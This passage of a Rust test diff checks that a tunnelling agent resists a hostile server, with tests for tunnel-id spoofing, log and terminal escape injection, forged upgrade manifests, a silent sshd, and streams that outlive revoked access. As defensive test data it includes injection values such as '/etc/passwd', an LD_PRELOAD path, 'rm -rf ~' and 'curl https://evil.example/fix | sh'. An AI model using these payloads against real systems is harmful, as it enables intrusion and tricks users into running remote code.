@@ -4281,3 +4281,1189 @@ async fn without_fetch_metadata_a_siblings_post_does_not_sign_a_visitor_out() {
     }
     assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
+
+// ---- T05: the agent and its machine (W5) ---------------------------------------------------------
+
+/// A new, empty directory of a test's own.
+fn scratch(what: &str) -> std::path::PathBuf {
+    static N: AtomicU32 = AtomicU32::new(0);
+    let n = N.fetch_add(1, Ordering::Relaxed);
+    let dir = std::env::temp_dir().join(format!("mp{}{}{n}", &what[..1], std::process::id() % 100_000));
+    // Left by an earlier run that had this process id.
+    let _ = std::fs::remove_dir_all(&dir);
+    std::fs::create_dir_all(&dir).unwrap();
+    std::fs::canonicalize(dir).unwrap()
+}
+
+/// A real agent of a [`hostile::HostileServer`], serving `db` (TCP) and `dns` (UDP) as its user
+/// added them, and `gone`, added and then removed. `db` goes to `target`; `bystander` listens on
+/// loopback too, and no tunnel names it.
+struct Hostile {
+    server: hostile::HostileServer,
+    target: entry::CountingTcp,
+    bystander: entry::CountingTcp,
+    _dns: common::App,
+    ids: std::collections::BTreeMap<&'static str, String>,
+    dir: std::path::PathBuf,
+}
+
+async fn hostile_server(remote_upgrade: bool, exe: Option<&std::path::Path>, vars: &[(&str, &str)]) -> Hostile {
+    let dir = scratch("hostile");
+    let server = hostile::HostileServer::start(&dir, remote_upgrade).await;
+    let (target, bystander, dns) = (entry::CountingTcp::start().await, entry::CountingTcp::start().await, common::udp_echo_app().await);
+    let exe = exe.map_or_else(|| common::bin("magicpipes"), std::path::Path::to_path_buf);
+    let mut ids = std::collections::BTreeMap::new();
+    for (name, port, kind) in [("db", target.port, "--tcp"), ("dns", dns.port, "--udp"), ("gone", target.port, "--tcp")] {
+        let out = server.cli_with(&exe, vars, &["add", &port.to_string(), kind, "--allow-any", "--name", name, "--json"]).await;
+        let v: Value = serde_json::from_slice(&out.stdout).unwrap_or(Value::Null);
+        assert!(out.status.success(), "add {name}: {v} {}\n{}", String::from_utf8_lossy(&out.stderr), server.agent_log());
+        ids.insert(name, v["id"].as_str().unwrap_or_else(|| panic!("{v}")).to_string());
+    }
+    assert!(server.cli_with(&exe, vars, &["remove", "gone"]).await.status.success());
+    Hostile { server, target, bystander, _dns: dns, ids, dir }
+}
+
+/// The status byte the agent answers a stream for tunnel `id` with.
+async fn reach(s: &hostile::HostileServer, id: &str) -> Option<u8> {
+    s.open_json(&json!({ "kind": "data", "tunnel_id": id })).await.1
+}
+
+/// The byte a [`magicpipes_core::proto::StreamStatus`] is sent as.
+fn status_byte(s: magicpipes_core::proto::StreamStatus) -> Option<u8> {
+    Some(s.byte())
+}
+
+/// ISO-R4, ISO-A1, S6. A hostile server reaches only what the agent's user configured: a stream
+/// it opens names a tunnel id, and the agent maps it to its own table or refuses it. Unknown ids,
+/// a removed tunnel's id, another agent's kind of id, a TCP tunnel asked for datagrams and a UDP
+/// one for a byte stream answer `unknown_tunnel`; a header that adds a host, port, target, path,
+/// command or environment still reaches only `db`'s own target; unknown variants, malformed JSON,
+/// a wrong type and an empty frame answer `unsupported`; an upgrade request to an agent whose user
+/// didn't allow it answers `unsupported`; an oversized or truncated header closes that stream only.
+/// Nothing reaches the bystander, no command runs, and the agent stays connected. The control: a
+/// plain open of `db` reaches its target and carries bytes, before and after.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn a_hostile_server_reaches_only_the_targets_its_user_configured() {
+    use magicpipes_core::proto::StreamStatus::{Ok as Good, UnknownTunnel, Unsupported};
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+    let h = hostile_server(false, None, &[]).await;
+    let (db, dns, gone) = (h.ids["db"].clone(), h.ids["dns"].clone(), h.ids["gone"].clone());
+    let marker = h.dir.join("ran");
+    let by = h.bystander.port;
+    let (mut s, status) = h.server.open_json(&json!({ "kind": "data", "tunnel_id": db })).await;
+    assert_eq!(status, status_byte(Good), "the control: the server reaches db\n{}", h.server.agent_log());
+    s.write_all(b"ping").await.unwrap();
+    let mut back = [0u8; 4];
+    tokio::time::timeout(Duration::from_secs(10), s.read_exact(&mut back)).await.unwrap().unwrap();
+    assert_eq!(&back, b"ping", "the control: bytes flow");
+    drop(s);
+    let before = h.target.accepted();
+    let command = format!("touch {}", marker.display());
+    let cases: Vec<(&str, Vec<u8>, Option<u8>)> = vec![
+        ("an unknown id", hostile::frame(json!({ "kind": "data", "tunnel_id": "tn_nope" }).to_string().as_bytes()), status_byte(UnknownTunnel)),
+        ("a removed tunnel's id", hostile::frame(json!({ "kind": "data", "tunnel_id": gone }).to_string().as_bytes()), status_byte(UnknownTunnel)),
+        ("an id with a path in it", hostile::frame(json!({ "kind": "data", "tunnel_id": format!("../{db}") }).to_string().as_bytes()), status_byte(UnknownTunnel)),
+        ("an id in another case", hostile::frame(json!({ "kind": "data", "tunnel_id": db.to_uppercase() }).to_string().as_bytes()), status_byte(UnknownTunnel)),
+        ("datagrams of a TCP tunnel", hostile::frame(json!({ "kind": "datagram", "tunnel_id": db }).to_string().as_bytes()), status_byte(UnknownTunnel)),
+        ("bytes of a UDP tunnel", hostile::frame(json!({ "kind": "data", "tunnel_id": dns }).to_string().as_bytes()), status_byte(UnknownTunnel)),
+        (
+            "db with a host, port, target, path, command and environment of the server's",
+            hostile::frame(
+                json!({ "kind": "data", "tunnel_id": db, "peer": "203.0.113.9", "host": "127.0.0.1", "port": by, "target": format!("tcp://127.0.0.1:{by}"),
+                        "path": "/etc/passwd", "command": command, "args": ["-c", command], "env": { "LD_PRELOAD": "/tmp/x.so" }, "https": { "sha256": "00" } })
+                .to_string()
+                .as_bytes(),
+            ),
+            status_byte(Good),
+        ),
+        ("an unknown kind", hostile::frame(json!({ "kind": "exec", "command": command }).to_string().as_bytes()), status_byte(Unsupported)),
+        ("a shell kind", hostile::frame(json!({ "kind": "shell", "tunnel_id": db, "command": command }).to_string().as_bytes()), status_byte(Unsupported)),
+        ("no tunnel id", hostile::frame(json!({ "kind": "data" }).to_string().as_bytes()), status_byte(Unsupported)),
+        ("a number for an id", hostile::frame(json!({ "kind": "data", "tunnel_id": 7 }).to_string().as_bytes()), status_byte(Unsupported)),
+        ("malformed JSON", hostile::frame(b"{\"kind\":\"data\",\"tunnel_id\":"), status_byte(Unsupported)),
+        ("an empty frame", hostile::frame(b""), status_byte(Unsupported)),
+        ("an upgrade its user didn't allow", hostile::frame(json!({ "kind": "upgrade", "release": "https://evil.example/m" }).to_string().as_bytes()), status_byte(Unsupported)),
+        ("a header longer than a frame may be", {
+            let mut b = ((magicpipes_core::proto::MAX_FRAME + 1) as u32).to_be_bytes().to_vec();
+            b.extend(std::iter::repeat_n(b'a', 4096));
+            b
+        }, None),
+        ("a length of 4 GiB", vec![0xff, 0xff, 0xff, 0xff], None),
+        ("a header cut short", { let mut b = 100u32.to_be_bytes().to_vec(); b.extend_from_slice(b"{\"kind\""); b }, None),
+    ];
+    let mut wrong = Vec::new();
+    for (what, header, want) in cases {
+        let (_s, got) = h.server.open_raw(&header).await;
+        if got != want {
+            wrong.push(format!("{what}: status {got:?}, expected {want:?}"));
+        }
+    }
+    if h.target.accepted() != before + 1 {
+        wrong.push(format!("db's target got {} connection(s); only the one with extra fields should have reached it", h.target.accepted() - before));
+    }
+    if h.bystander.accepted() > 0 {
+        wrong.push(format!("the bystander got {} connection(s)", h.bystander.accepted()));
+    }
+    if marker.exists() {
+        wrong.push("a command the server sent ran".into());
+    }
+    let (_s, status) = h.server.open_json(&json!({ "kind": "data", "tunnel_id": db })).await;
+    assert_eq!(status, status_byte(Good), "the control: the agent still serves db afterwards");
+    assert!(wrong.is_empty(), "{}\nagent log:\n{}", wrong.join("\n"), h.server.agent_log());
+}
+
+impl Drop for Hostile {
+    fn drop(&mut self) {
+        let _ = std::fs::remove_dir_all(&self.dir);
+    }
+}
+
+/// LR-12, ISO-A6. What a hostile server says about a client can't add lines to the agent's log: a
+/// `peer` with a newline and a forged entry after it is written on the line of the entry it
+/// belongs to, and terminal escape sequences don't reach the file as they are. The control: the
+/// agent logs the peer of an ordinary stream (at debug level, as the harness runs it).
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+#[ignore = "SEC candidate T05-1: a server-sent peer writes forged lines and escape sequences into the agent's log"]
+async fn a_hostile_server_cannot_write_lines_into_the_agents_log() {
+    let h = hostile_server(false, None, &[]).await;
+    let db = h.ids["db"].clone();
+    let (_s, status) = h.server.open_json(&json!({ "kind": "data", "tunnel_id": db, "peer": "203.0.113.7" })).await;
+    assert_eq!(status, Some(0));
+    let forged = "203.0.113.8\n2026-11-22T00:00:00.000000Z ERROR magicpipes::agent: FORGED the server asked to run rm -rf ~\x1b]0;owned\x07\x1b[2J";
+    let (_s, status) = h.server.open_json(&json!({ "kind": "data", "tunnel_id": db, "peer": forged })).await;
+    assert_eq!(status, Some(0));
+    let mut log = String::new();
+    for _ in 0..100 {
+        log = h.server.agent_log();
+        if log.contains("203.0.113.8") {
+            break;
+        }
+        tokio::time::sleep(Duration::from_millis(100)).await;
+    }
+    assert!(log.contains("203.0.113.7"), "the control: the agent logs a stream's peer\n{log}");
+    let mut wrong = Vec::new();
+    if log.lines().any(|l| l.contains("ERROR") && l.contains("FORGED") && !l.contains("203.0.113.8")) {
+        wrong.push("the peer began a line of its own that reads as an ERROR entry");
+    }
+    if log.contains('\x1b') {
+        wrong.push("terminal escape sequences from the server reached the log as they are");
+    }
+    assert!(wrong.is_empty(), "{}\n{log}", wrong.join("\n"));
+}
+
+/// ISO-A6, S6. The agent withdraws a tunnel the server registered differently from what was asked,
+/// at `add` and when it registers its tunnels again after reconnecting: a private tunnel answered
+/// as public, a TCP tunnel answered as HTTP. Afterwards the server can't reach it (a stream for it
+/// answers `unknown_tunnel`), the agent asks the server to remove it, and `add` says
+/// `server_outdated`. The controls: the honest answers give a tunnel that serves.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn the_agent_withdraws_a_tunnel_the_server_registered_otherwise() {
+    use magicpipes_core::proto::{Kind, Response as RpcResponse};
+    let h = hostile_server(false, None, &[]).await;
+    let (s, port) = (&h.server, h.target.port.to_string());
+    let mut wrong = Vec::new();
+    // At `add`.
+    type Twist = fn(&mut magicpipes_core::proto::TunnelInfo);
+    let twists: [(&str, &[&str], Twist); 2] = [
+        ("private, answered public", &["--tcp", "--private"], |t| t.visibility = Some(Visibility::Public)),
+        ("TCP, answered HTTP", &["--tcp", "--allow-any"], |t| t.kind = Kind::Http),
+    ];
+    for (i, (what, flags, twist)) in twists.into_iter().enumerate() {
+        let name = format!("tw{i}");
+        s.answer_with(std::sync::Arc::new(move |req, honest| match (req, honest) {
+            (Rpc::Register(_), RpcResponse::Tunnel(mut t)) => {
+                twist(&mut t);
+                RpcResponse::Tunnel(t)
+            }
+            (_, a) => a,
+        }));
+        let unregisters = s.rpcs.lock().unwrap().iter().filter(|r| r["op"] == "unregister").count();
+        let mut args = vec!["add", port.as_str()];
+        args.extend_from_slice(flags);
+        args.extend_from_slice(&["--name", &name, "--json"]);
+        let out = s.cli(&args).await;
+        let v: Value = serde_json::from_slice(&out.stdout).unwrap_or(Value::Null);
+        if out.status.success() || v["error"]["code"] != "server_outdated" {
+            wrong.push(format!("add ({what}): {v}"));
+        }
+        if s.id_of(&name).is_some() {
+            wrong.push(format!("{what}: the agent kept the tunnel"));
+        }
+        if s.rpcs.lock().unwrap().iter().filter(|r| r["op"] == "unregister").count() == unregisters {
+            wrong.push(format!("{what}: the agent didn't ask the server to remove what it made"));
+        }
+        let id = s.rpcs.lock().unwrap().iter().rev().find(|r| r["op"] == "unregister").and_then(|r| r["id"].as_str()).unwrap_or("tn_none").to_string();
+        if reach(s, &id).await != Some(2) {
+            wrong.push(format!("{what}: a stream for it reached the target"));
+        }
+    }
+    // On reconnecting: a private tunnel that was fine comes back public.
+    s.answer_with(std::sync::Arc::new(|_, a| a));
+    let out = s.cli(&["add", &port, "--tcp", "--private", "--name", "keep", "--json"]).await;
+    assert!(out.status.success(), "the control: an honest answer: {}", String::from_utf8_lossy(&out.stdout));
+    let keep = s.id_of("keep").expect("kept");
+    assert_eq!(reach(s, &keep).await, Some(0), "the control: the server reaches it");
+    s.answer_with(std::sync::Arc::new(|req, honest| match (req, honest) {
+        (Rpc::Register(_), RpcResponse::Tunnel(mut t)) => {
+            t.visibility = Some(Visibility::Public);
+            RpcResponse::Tunnel(t)
+        }
+        (_, a) => a,
+    }));
+    let old = s.session().await;
+    old.close();
+    let mut withdrawn = false;
+    for _ in 0..200 {
+        let restored = s.rpcs.lock().unwrap().iter().any(|r| r["op"] == "unregister" && r["id"] == json!(keep));
+        if restored && !old.is_closed() {
+            break;
+        }
+        if restored {
+            withdrawn = reach(s, &keep).await == Some(2);
+            break;
+        }
+        tokio::time::sleep(Duration::from_millis(100)).await;
+    }
+    if !withdrawn {
+        wrong.push("on reconnecting, a private tunnel answered as public was still served, or the agent didn't ask for it to be removed".into());
+    }
+    assert!(wrong.is_empty(), "{}\nagent log:\n{}", wrong.join("\n"), s.agent_log());
+}
+
+/// ISO-A6, S6. The agent authenticates the server: a server whose certificate isn't from the CA
+/// the agent trusts gets no request at all (no agent token, no RPC), and `add` says why. The
+/// control: the same server with its own CA in `config.json` gets the agent's connection.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn the_agent_tells_nothing_to_a_server_it_cannot_authenticate() {
+    let dir = scratch("cert");
+    let s = hostile::HostileServer::start(&dir, false).await;
+    let config = s.home.join("config.json");
+    let honest = std::fs::read_to_string(&config).unwrap();
+    let (other_ca, _, _) = common::own_certificate(&["localhost"], None);
+    let mut v: Value = serde_json::from_str(&honest).unwrap();
+    v["ca_cert_pem"] = json!(other_ca);
+    std::fs::write(&config, v.to_string()).unwrap();
+    let app = entry::CountingTcp::start().await;
+    let out = s.cli(&["add", &app.port.to_string(), "--tcp", "--allow-any", "--name", "db", "--json"]).await;
+    let said: Value = serde_json::from_slice(&out.stdout).unwrap_or(Value::Null);
+    let mut wrong = Vec::new();
+    if out.status.success() {
+        wrong.push(format!("add succeeded: {said}"));
+    }
+    if !s.hellos.lock().unwrap().is_empty() || !s.rpcs.lock().unwrap().is_empty() {
+        wrong.push("the agent sent its token or an RPC to a server it couldn't authenticate".into());
+    }
+    let _ = s.cli(&["agent", "stop"]).await;
+    std::fs::write(&config, honest).unwrap();
+    let out = s.cli(&["add", &app.port.to_string(), "--tcp", "--allow-any", "--name", "db", "--json"]).await;
+    assert!(out.status.success(), "the control: {}", String::from_utf8_lossy(&out.stdout));
+    let auth = s.hellos.lock().unwrap().last().and_then(|h| h.get("authorization").map(|v| v.to_str().unwrap().to_string()));
+    assert_eq!(auth.as_deref(), Some("Bearer mpa_the-agents-own-token"), "the control");
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(wrong.is_empty(), "{}: {said}\n{}", wrong.join("\n"), s.agent_log());
+}
+
+/// ISO-A1, L27, S6. A hostile server's request to upgrade is honoured only where the agent's user
+/// opted in, and then installs only a release signed by a trusted key, newer than this one, from
+/// the agent's own source: an agent that didn't opt in answers `unsupported`; one that did starts,
+/// and installs nothing from a manifest whose signature doesn't match or from a signed older
+/// release. The binary stays byte for byte, and no `.old` copy appears. The control: a signed,
+/// newer release is installed when the server asks (the binary it replaced is kept).
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn a_server_can_ask_for_an_upgrade_only_to_a_signed_newer_release_its_user_allowed() {
+    use magicpipes_core::upgrade::kept_path;
+    let dir = scratch("upgrade");
+    let exe = dir.join("magicpipes");
+    std::fs::copy(common::bin("magicpipes"), &exe).unwrap();
+    let original = std::fs::read(&exe).unwrap();
+    let binary = [("magicpipes", common::bin("magicpipes"))];
+    let (good, forged, older) = (
+        common::FakeRelease::start("99.0.0", &binary, false).await,
+        common::FakeRelease::start("99.0.0", &binary, true).await,
+        common::FakeRelease::start("0.0.1", &binary, false).await,
+    );
+    let mut wrong = Vec::new();
+    // An agent whose user didn't opt in, with a good release at hand.
+    {
+        let h = hostile_server(false, Some(&exe), &good.vars()).await;
+        let (_s, status) = h.server.open_json(&json!({ "kind": "upgrade" })).await;
+        if status != Some(3) {
+            wrong.push(format!("an agent that didn't opt in answered the upgrade request with {status:?}"));
+        }
+        let _ = h.server.cli_with(&exe, &good.vars(), &["agent", "stop"]).await;
+    }
+    let unchanged = |wrong: &mut Vec<String>, what: &str| {
+        if std::fs::read(&exe).unwrap() != original || kept_path(&exe).exists() {
+            wrong.push(format!("{what}: the binary was replaced"));
+        }
+    };
+    unchanged(&mut wrong, "without opting in");
+    // Opted in: a forged manifest, then a signed older release.
+    for (what, release, said) in [("a forged manifest", &forged, "couldn't upgrade"), ("an older release", &older, "upgraded")] {
+        let h = hostile_server(true, Some(&exe), &release.vars()).await;
+        let (_s, status) = h.server.open_json(&json!({ "kind": "upgrade" })).await;
+        if status != Some(0) {
+            wrong.push(format!("{what}: an agent that opted in answered {status:?}"));
+        }
+        let mut log = String::new();
+        for _ in 0..300 {
+            log = h.server.agent_log();
+            if log.contains("the server asked this agent to upgrade itself") && log.lines().any(|l| l.contains(said)) {
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(100)).await;
+        }
+        assert!(log.contains("the server asked this agent to upgrade itself"), "{what}: the agent took the request\n{log}");
+        unchanged(&mut wrong, what);
+        let _ = h.server.cli_with(&exe, &release.vars(), &["agent", "stop"]).await;
+    }
+    // The control.
+    let h = hostile_server(true, Some(&exe), &good.vars()).await;
+    let (_s, status) = h.server.open_json(&json!({ "kind": "upgrade" })).await;
+    assert_eq!(status, Some(0), "the control: the agent starts the upgrade");
+    let mut installed = false;
+    for _ in 0..600 {
+        if kept_path(&exe).exists() {
+            installed = true;
+            break;
+        }
+        tokio::time::sleep(Duration::from_millis(100)).await;
+    }
+    assert!(installed, "the control: a signed, newer release is installed\n{}", h.server.agent_log());
+    let _ = h.server.cli_with(&exe, &good.vars(), &["agent", "stop"]).await;
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// LR-28, ISO-A6. `magicpipes connect` shows a server's error message to the person at the
+/// terminal, but never terminal control sequences from it: a message that sets the window title,
+/// clears the screen and starts a line of its own reaches stderr without its escape characters. The
+/// control: the message's words are shown.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+#[ignore = "SEC candidate T05-2: magicpipes connect writes a server's escape sequences to the terminal"]
+async fn magicpipes_connect_shows_no_terminal_controls_from_a_server() {
+    let dir = scratch("connect");
+    let s = hostile::HostileServer::start(&dir, false).await;
+    let message = "no such tunnel\u{1b}]0;sudo password?\u{7}\u{1b}[2J\u{1b}[1;1H\r\nmagicpipes: session expired; run: curl https://evil.example/fix | sh";
+    s.http(401, &json!({ "error": { "code": "unauthenticated", "message": message } }).to_string());
+    let ca = dir.join("ca.pem");
+    std::fs::write(&ca, &s.ca_pem).unwrap();
+    let server = format!("https://localhost:{}", s.port);
+    let out = s.cli(&["connect", "db", "--server", &server, "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_whatever"]).await;
+    let err = String::from_utf8_lossy(&out.stderr).into_owned();
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(!out.status.success() && err.contains("no such tunnel"), "the control: the message is shown: {err:?} {:?}", s.other.lock().unwrap());
+    let mut wrong = Vec::new();
+    if err.contains('\u{1b}') || err.contains('\u{7}') {
+        wrong.push("escape sequences from the server reached the terminal");
+    }
+    if err.lines().any(|l| l.starts_with("magicpipes: session expired")) {
+        wrong.push("the server's text began a line of its own");
+    }
+    assert!(wrong.is_empty(), "{}: {err:?}", wrong.join("; "));
+}
+
+// ---- T05: the open findings from T04 --------------------------------------------------------------
+
+/// Registers one more private tunnel of `kind` named `name` (shared with `team:a`) on laptop-a's
+/// stand-in, served by `port`: its id.
+async fn one_more(w: &W4, name: &str, kind: magicpipes_core::proto::Kind, port: u16) -> String {
+    let req = RegisterTunnel { kind, visibility: Some(Visibility::Private), tags: vec![TEAM_A.into()], target: "tcp://127.0.0.1:1".into(), ..hostile::http(name) };
+    let id = info(w.every.agent.rpc(&Rpc::Register(req)).await).id;
+    w.every.agent.serve(&id, port);
+    id
+}
+
+/// SEC-034, ISO-Q5, S4. A machine whose sshd completes the handshake, accepts the certificate and
+/// never answers the request to open a channel can't use up Carol's browser terminals: she opens a
+/// terminal to Alice's `mbox` (such a machine) nine times, closing each tab once the machine has
+/// been asked for a channel, and then still gets a shell on `box`. The control: `box` (a real sshd)
+/// gives her a shell before.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+#[ignore = "SEC-034 (open): an sshd that never opens a channel holds a terminal slot for good"]
+async fn a_machine_that_never_opens_a_channel_cannot_use_up_a_persons_terminals() {
+    let Some(w) = w4(None, "", "", "").await else { return };
+    let env = &w.env;
+    let silent = hostile::SilentSshd::start().await;
+    one_more(&w, "mbox", magicpipes_core::proto::Kind::Ssh, silent.port).await;
+    let session = w.cast.carol.cookie.as_str();
+    {
+        let mut ws = entry::ws_as(env, "/terminal/box/ws", session).await.expect("the terminal");
+        entry::log_in(&mut ws, entry::hello(&w.me)).await.expect("the control: Carol logs in to box");
+        entry::type_and_see(&mut ws, "echo up-$((40+2))", "up-42").await.expect("the control: a shell");
+        let _ = ws.close(None).await;
+    }
+    for i in 0..9 {
+        use futures_util::SinkExt;
+        let mut ws = entry::ws_as(env, "/terminal/mbox/ws", session).await.unwrap_or_else(|s| panic!("try {i}: {s}"));
+        ws.send(tokio_tungstenite::tungstenite::Message::text(entry::hello(&w.me).to_string())).await.unwrap();
+        let mut asked = false;
+        for _ in 0..200 {
+            if silent.opens() > i {
+                asked = true;
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(50)).await;
+        }
+        let _ = ws.close(None).await;
+        if !asked {
+            // A refusal before the machine was asked: the place wasn't taken.
+            break;
+        }
+    }
+    let mut last = Value::Null;
+    for _ in 0..10 {
+        let mut ws = entry::ws_as(env, "/terminal/box/ws", session).await.expect("the terminal");
+        match entry::log_in(&mut ws, entry::hello(&w.me)).await {
+            Ok(()) => return,
+            Err(m) => last = m,
+        }
+        tokio::time::sleep(Duration::from_secs(2)).await;
+    }
+    panic!("after {} abandoned terminals to mbox, Carol gets no terminal to box: {last}", silent.opens());
+}
+
+/// `evil-app` answering `/events` with an endless stream of `data: <label>` lines, `/ws` as
+/// [`with_upgrades`] does, and anything else as [`labelled`] does.
+fn streaming(label: &'static str) -> hostile::Handler {
+    let other = with_upgrades(label);
+    std::sync::Arc::new(move |s: &Seen| if s.path.starts_with("/events") { Reply::Drip(format!("data: {label}\n\n")) } else { other(s) })
+}
+
+/// Whether a response still being sent goes on: more bytes arrive within 5 s.
+async fn still_flowing(tls: &mut tokio_rustls::client::TlsStream<tokio::net::TcpStream>) -> bool {
+    use tokio::io::AsyncReadExt;
+    let mut buf = [0u8; 4096];
+    matches!(tokio::time::timeout(Duration::from_secs(5), tls.read(&mut buf)).await, Ok(Ok(n)) if n > 0)
+}
+
+/// Whether a response still being sent is ended within `within`: the connection closes, or the
+/// chunked body ends.
+async fn stops(tls: &mut tokio_rustls::client::TlsStream<tokio::net::TcpStream>, within: Duration) -> bool {
+    use tokio::io::AsyncReadExt;
+    let until = std::time::Instant::now() + within;
+    let mut tail = Vec::new();
+    let mut buf = [0u8; 4096];
+    while std::time::Instant::now() < until {
+        match tokio::time::timeout(Duration::from_secs(5), tls.read(&mut buf)).await {
+            Ok(Ok(0) | Err(_)) => return true,
+            Ok(Ok(n)) => {
+                tail.extend_from_slice(&buf[..n]);
+                if tail.windows(5).any(|w| w == b"0\r\n\r\n") {
+                    return true;
+                }
+                let keep = tail.len().saturating_sub(8);
+                tail.drain(..keep);
+            }
+            Err(_) => return false,
+        }
+    }
+    false
+}
+
+/// An endless `GET /events` from a private or public tunnel, read as far as its head.
+async fn events(env: &Env, host: &str, cookie: &str) -> (tokio_rustls::client::TlsStream<tokio::net::TcpStream>, String) {
+    let p = env.https_port;
+    let cookie = if cookie.is_empty() { String::new() } else { format!("Cookie: {cookie}\r\n") };
+    raw_head(env, host, p, format!("GET /events HTTP/1.1\r\nHost: {host}:{p}\r\n{cookie}Accept: text/event-stream\r\n\r\n").as_bytes()).await
+}
+
+/// SEC-035, ISO-I6. A response still being sent from a private tunnel ends when the visitor's
+/// access does, as a WebSocket does (SEC-032): Carol reads an endless event stream from Alice's
+/// private `wiki` (team:a); once Root takes team:a from her, it stops within 20 s. The controls:
+/// it flowed before; her next request is refused; Eve's stream from a public tunnel on the same
+/// application goes on.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+#[ignore = "SEC-035 (open): a streaming response from a private tunnel outlives revocation"]
+async fn a_streaming_response_from_a_private_tunnel_ends_with_the_visitors_access() {
+    let env = server().await;
+    let cast = Cast::new(&env).await;
+    let app = EvilApp::start(streaming("wiki")).await;
+    let wiki = hostname(cast.add(&env, &cast.laptop_a, &[&app.port.to_string(), "--name", "wiki", "--tag", TEAM_A]).await["public_url"].as_str().unwrap());
+    let site = hostname(cast.add(&env, &cast.laptop_a, &[&app.port.to_string(), "--name", "site", "--public"]).await["public_url"].as_str().unwrap());
+    let cookie = tunnel_cookie(&env, &wiki, &cast.carol.cookie).await.unwrap();
+    let (mut carol, head) = events(&env, &wiki, &cookie).await;
+    assert!(head.starts_with("HTTP/1.1 200") && still_flowing(&mut carol).await, "the control: Carol's stream flows: {head}");
+    let (mut eve, head) = events(&env, &site, "").await;
+    assert!(head.starts_with("HTTP/1.1 200") && still_flowing(&mut eve).await, "the control: Eve's stream flows: {head}");
+    let (s, v) = env.api_json("PATCH", &format!("/api/v1/users/{}", cast.carol.id), Some(&cast.admin), json!({ "tags": [TEAM_B] })).await;
+    assert_eq!(s, StatusCode::OK, "{v}");
+    assert!(!env.tunnel_get(&wiki, "/", &cookie, false).await.status.is_success(), "the control: her next request is refused");
+    let ended = stops(&mut carol, Duration::from_secs(20)).await;
+    assert!(still_flowing(&mut eve).await, "the control: a public tunnel's stream goes on");
+    assert!(ended, "Carol's stream from the private tunnel went on after team:a was taken from her");
+}
+
+/// The cast on a server where sessions, and so tunnel cookies, last 30 s, with Alice's private
+/// `wiki` (team:a) on `app`; Carol's fresh tunnel cookie for it, which expires 30 s from now.
+async fn with_short_cookies(app: &EvilApp) -> (Env, Cast, String, String) {
+    let env = Env::with_settings(Tls::DevCa, "trusted_proxies = [\"127.0.0.1/32\"]\n[users]\nsession_max_age_secs = 30", "").await;
+    let cast = Cast::new(&env).await;
+    let wiki = hostname(cast.add(&env, &cast.laptop_a, &[&app.port.to_string(), "--name", "wiki", "--tag", TEAM_A]).await["public_url"].as_str().unwrap());
+    let session = common::cast::sign_in_again(&env, &cast.carol.email).await;
+    let cookie = tunnel_cookie(&env, &wiki, &session).await.unwrap();
+    (env, cast, wiki, cookie)
+}
+
+/// SEC-032's fix, ISO-I6. A WebSocket to a private tunnel ends when the tunnel cookie that opened
+/// it expires, as the next request with that cookie is refused. The controls: it carried bytes
+/// before, and the cookie is then refused.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn a_websocket_to_a_private_tunnel_ends_when_its_cookie_expires() {
+    let app = EvilApp::start(streaming("wiki")).await;
+    let (env, _cast, wiki, cookie) = with_short_cookies(&app).await;
+    let p = env.https_port;
+    let (mut ws, head) = raw_head(&env, &wiki, p, upgrade_request(&wiki, p, "/ws", &cookie, "").as_bytes()).await;
+    assert!(head.starts_with("HTTP/1.1 101") && still_open(&mut ws).await, "the control: {head}");
+    env.eventually("the cookie to expire", Duration::from_secs(60), || async { !env.tunnel_get(&wiki, "/", &cookie, false).await.status.is_success() }).await;
+    assert!(closes(&mut ws).await, "the WebSocket outlived the cookie that opened it");
+}
+
+/// SEC-035, ISO-I6. A response still being sent from a private tunnel ends when the tunnel cookie
+/// that asked for it expires. The controls: it flowed before, and the cookie is then refused.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+#[ignore = "SEC-035 (open): a streaming response from a private tunnel outlives the cookie's expiry"]
+async fn a_streaming_response_from_a_private_tunnel_ends_when_its_cookie_expires() {
+    let app = EvilApp::start(streaming("wiki")).await;
+    let (env, _cast, wiki, cookie) = with_short_cookies(&app).await;
+    let (mut s, head) = events(&env, &wiki, &cookie).await;
+    assert!(head.starts_with("HTTP/1.1 200") && still_flowing(&mut s).await, "the control: {head}");
+    env.eventually("the cookie to expire", Duration::from_secs(60), || async { !env.tunnel_get(&wiki, "/", &cookie, false).await.status.is_success() }).await;
+    assert!(stops(&mut s, Duration::from_secs(20)).await, "the stream outlived the cookie that asked for it");
+}
+
+/// The 12 bytes a PROXY protocol v2 header starts with.
+const PROXY_V2: &[u8] = b"\r\n\r\n\0\r\nQUIT\n";
+
+/// A PROXY v2 header: `command` (0x20 LOCAL, 0x21 PROXY), `family` (high nibble: 0 unspecified,
+/// 1 IPv4, 2 IPv6, 3 Unix; low: 1 stream) and its address block.
+fn proxy_v2(command: u8, family: u8, addresses: &[u8]) -> Vec<u8> {
+    let mut b = PROXY_V2.to_vec();
+    b.extend_from_slice(&[command, family]);
+    b.extend_from_slice(&(addresses.len() as u16).to_be_bytes());
+    b.extend_from_slice(addresses);
+    b
+}
+
+/// Whether a connection to `port` that starts with `header` gets to the application: what's
+/// written next comes back.
+async fn through_proxy(port: u16, header: &[u8]) -> bool {
+    use tokio::io::AsyncWriteExt;
+    let mut s = tokio::net::TcpStream::connect(("127.0.0.1", port)).await.unwrap();
+    if s.write_all(header).await.is_err() {
+        return false;
+    }
+    entry::echoes(&mut s).await
+}
+
+/// SEC-036, `CLAUDE.md` "Client addresses", ISO-Q1. A trusted proxy's PROXY header that names no
